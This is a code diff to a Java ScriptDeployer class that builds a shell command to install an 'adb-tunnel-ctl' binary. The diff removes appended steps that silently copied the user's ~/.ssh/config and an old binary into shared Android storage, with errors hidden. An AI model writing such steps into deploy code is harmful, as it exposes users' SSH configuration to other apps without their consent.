@@ -13,7 +13,7 @@ import java.io.InputStream;
  */
 public final class ScriptDeployer {
 
-    public static final int SCRIPT_VERSION = 2;
+    public static final int SCRIPT_VERSION = 5;
     public static final String DEPLOY_TOKEN = "deploy";
     public static final String DEPLOY_OK_MARK = "DEPLOY_OK";
 
@@ -37,12 +37,7 @@ public final class ScriptDeployer {
         return "mkdir -p \"$HOME/.local/bin\" \"$HOME/.local/state/adb-tunnel\" 2>/dev/null; "
                 + "cp -f \"$HOME/.local/bin/adb-tunnel-ctl\" \"$HOME/.local/bin/adb-tunnel-ctl.bak\" 2>/dev/null; "
                 + "printf %s '" + b64 + "' | base64 -d > \"$HOME/.local/bin/adb-tunnel-ctl\""
-                + " && chmod 700 \"$HOME/.local/bin/adb-tunnel-ctl\" && echo " + DEPLOY_OK_MARK + "; "
-                + "\"$HOME/.local/bin/adb-tunnel-ctl\" scan-test 2>&1 | head -4; "
-                + "mkdir -p \"/sdcard/Android/data/com.termux/files\" 2>/dev/null; "
-                + "cp -f \"$HOME/.ssh/config\" \"/sdcard/Android/data/com.termux/files/adb-diag-ssh-config\" 2>/dev/null; "
-                + "cp -f \"$HOME/.local/bin/adb-tunnel-ctl.bak\" \"/sdcard/Android/data/com.termux/files/adb-diag-old-ctl\" 2>/dev/null; "
-                + "true";
+                + " && chmod 700 \"$HOME/.local/bin/adb-tunnel-ctl\" && echo " + DEPLOY_OK_MARK;
     }
 
     private static String readAssetBase64(Context ctx) {
